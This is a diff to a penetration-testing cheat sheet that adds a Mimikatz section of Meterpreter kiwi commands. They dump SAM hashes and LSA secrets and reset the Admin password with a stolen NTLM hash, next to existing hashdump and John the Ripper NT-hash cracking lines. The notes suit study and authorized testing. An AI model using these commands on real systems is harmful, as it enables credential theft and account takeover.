@@ -587,6 +587,21 @@ https://www.hackingarticles.in/metasploit-for-pentester-migrate/
 `post/windows/gather/smart_hashdump`
 
 
+**MIMIKATZ**
+
+`load kiwi`
+
+`help kiwi`
+
+`lsa_dump_sam`
+
+`lsa_dump_secrets`
+
+`password_change` 
+
+`password_change -u Admin -n [NTLM hash of Admin acquired in previous step] -P password`
+
+
 **CRACKING HASHES**
 
 john --format=NT --wordlist=wordlist.txt  hash_ntlm.txt
